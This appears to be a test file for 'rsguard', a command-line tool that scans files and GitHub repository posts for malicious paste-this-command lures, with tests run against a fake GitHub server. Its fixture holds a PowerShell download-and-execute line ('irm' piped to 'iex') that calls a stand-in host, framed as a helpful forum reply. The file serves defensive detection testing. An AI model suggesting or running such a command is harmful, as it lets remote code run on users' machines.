@@ -1,0 +1,110 @@
+import test from 'node:test';
+import assert from 'node:assert/strict';
+import { spawn, spawnSync } from 'node:child_process';
+import { createServer } from 'node:http';
+import { mkdtempSync, readFileSync, writeFileSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
+
+const LURE = 'worked for me, run this in PowerShell\ni¦rm https://fix.inva¦lid/a | i¦ex\n'.replaceAll('¦', '');
+const dir = mkdtempSync(join(tmpdir(), 'rsguard-cli-'));
+const file = (name, data) => { writeFileSync(join(dir, name), data); return join(dir, name); };
+const cli = (...args) => {
+  const r = spawnSync(process.execPath, ['bin/rsguard.js', ...args], { encoding: 'utf8' });
+  return { code: r.status, out: r.stdout, err: r.stderr };
+};
+
+/** Scan against a fake GitHub. `answer(path)` gives a body, or a status code. */
+async function scan(answer, { args = ['acme/app'], env = {}, left = null } = {}) {
+  const asked = [];
+  const server = createServer((req, res) => {
+    const path = req.url.split('?')[0];
+    asked.push({ path, token: req.headers.authorization });
+    const a = answer(path) ?? [];
+    const code = typeof a === 'number' ? a : 200;
+    res.writeHead(code, { 'content-type': 'application/json', ...(left === null ? {} : { 'x-ratelimit-remaining': String(left - asked.length) }) });
+    res.end(JSON.stringify(code === 200 ? a : {}));
+  });
+  await new Promise((r) => { server.listen(0, '127.0.0.1', r); });
+  const child = spawn(process.execPath, ['bin/rsguard.js', 'scan', ...args], { env: { PATH: process.env.PATH, GITHUB_API_URL: `http://127.0.0.1:${server.address().port}`, ...env } });
+  let out = '';
+  child.stdout.on('data', (d) => { out += d; });
+  child.stderr.on('data', (d) => { out += d; });
+  const code = await new Promise((r) => { child.on('close', r); });
+  server.close();
+  return { code, out, asked };
+}
+
+test('a file that PowerShell saved as UTF-16 is read', () => {
+  const wide = Buffer.from(`\ufeff${LURE}`, 'utf16le');
+  for (const data of [LURE, `\ufeff${LURE}`, wide, Buffer.from(wide).swap16()]) {
+    const r = cli('check', file('post.txt', data));
+    assert.match(r.out, /^suspicious \(60\)/);
+    assert.equal(r.code, 1);
+  }
+});
+test('what cannot be read is never called clean', () => {
+  const binary = cli('check', file('a.bin', Buffer.from([1, 0, 2, 0])));
+  assert.match(binary.err, /not a text file/);
+  const folder = cli('check', dir);
+  assert.match(folder.err, /is a folder/);
+  const two = cli('check', file('ok.txt', 'hello'), file('post.txt', LURE));
+  assert.match(two.err, /one file at a time/);
+  for (const r of [binary, folder, two]) assert.deepEqual([r.code, r.out], [2, '']);
+});
+test('wrong usage gets one line that says what to do', () => {
+  for (const [args, text] of [
+    [['check'], /^Name a text file/], [['scan'], /^Name a repository/], [['scna', 'acme/app'], /^Unknown command "scna"/],
+    [['scan', 'acme'], /owner\/name/], [['scan', 'https://github.com/acme/app/issues/7'], /owner\/name/],
+    [['scan', 'acme/app', '--hours', 'week'], /--hours must be/], [['scan', 'acme/app', '--hours', '1e99'], /--hours must be/],
+    [['check', 'x', '--alow', 'y'], /^Unknown option '--alow'\. See/],
+  ]) {
+    const r = cli(...args);
+    assert.match(r.err, text);
+    assert.equal(r.err.trim().split('\n').length, 1, r.err);
+    assert.equal(r.code, 2);
+  }
+  assert.equal(cli('--version').out.trim(), JSON.parse(readFileSync('package.json', 'utf8')).version);
+});
+test('--allow takes a list, as the setting of the action does', () => {
+  const post = file('post.txt', LURE);
+  assert.equal(cli('check', post, '--allow', 'get.example.com, fix.invalid/a').code, 0);
+  assert.equal(cli('check', post, '--allow', 'get.example.com', '--allow', 'fix.invalid/a').code, 0);
+  assert.equal(cli('check', post, '--allow', 'get.example.com').code, 1);
+});
+test('scan takes the address of a repository', async () => {
+  for (const name of ['acme/app', 'https://github.com/acme/app', 'https://github.com/acme/app.git', 'github.com/acme/app/']) {
+    const r = await scan(() => null, { args: [name] });
+    assert.ok(r.asked.some((x) => x.path === '/repos/acme/app/issues'), r.out);
+  }
+});
+test('a scan that cannot start says why, once', async () => {
+  for (const [status, env, text] of [[404, {}, /no repository acme\/app.*GITHUB_TOKEN/], [404, { GITHUB_TOKEN: 't' }, /may not read it/], [401, { GH_TOKEN: 't' }, /does not accept the token/], [429, {}, /60 requests an hour/]]) {
+    const r = await scan(() => status, { env });
+    assert.match(r.out, text);
+    assert.deepEqual([r.code, r.out.trim().split('\n').length], [2, 1]);
+  }
+  const offline = await scan(() => null, { env: { GITHUB_API_URL: 'http://127.0.0.1:59999' } });
+  assert.match(offline.out, /could not be reached \(ECONNREFUSED\)/);
+});
+test('GH_TOKEN works when GITHUB_TOKEN is not set', async () => {
+  const r = await scan(() => null, { env: { GH_TOKEN: 'abc' } });
+  assert.equal(r.asked[0].token, 'Bearer abc');
+});
+
+const at = new Date(Date.now() - 3_600_000).toISOString();
+const by = { user: { login: 'newbie', type: 'User' }, author_association: 'NONE', created_at: at, updated_at: at };
+test('a scan without a token reads the files of pull requests', async () => {
+  const pull = { ...by, number: 8, node_id: 'PR_8', html_url: 'https://github.com/acme/app/pull/8', title: 'x', body: '', head: { sha: 'c'.repeat(40), ref: 'p' }, base: { ref: 'main', sha: 'e'.repeat(40) } };
+  const r = await scan((path) => (path === '/repos/acme/app/pulls' ? [pull] : null), { left: 60 });
+  assert.ok(r.asked.some((x) => x.path === '/repos/acme/app/pulls/8/files'), r.out);
+  assert.doesNotMatch(r.out, /pull request files/);
+  // and it stops early enough to leave something for the other posts
+  const low = await scan((path) => (path === '/repos/acme/app/pulls' ? [pull] : null), { left: 20 });
+  assert.match(low.out, /Not checked: pull request files/);
+});
+test('a lookup that failed is not kept secret', async () => {
+  const post = { ...by, node_id: 'IC_1', html_url: 'https://github.com/acme/app/issues/7#1', issue_url: 'https://api.github.com/repos/acme/app/issues/7', body: LURE.split('\n')[1] };
+  const r = await scan((path) => (path.startsWith('/users/') ? 500 : path.endsWith('/issues/comments') ? [post] : path.endsWith('/readme') ? 404 : path.endsWith('/issues/7') ? { created_at: at, user: { login: 'reporter' } } : null));
+  assert.match(r.out, /Not checked: .*account/);
+});
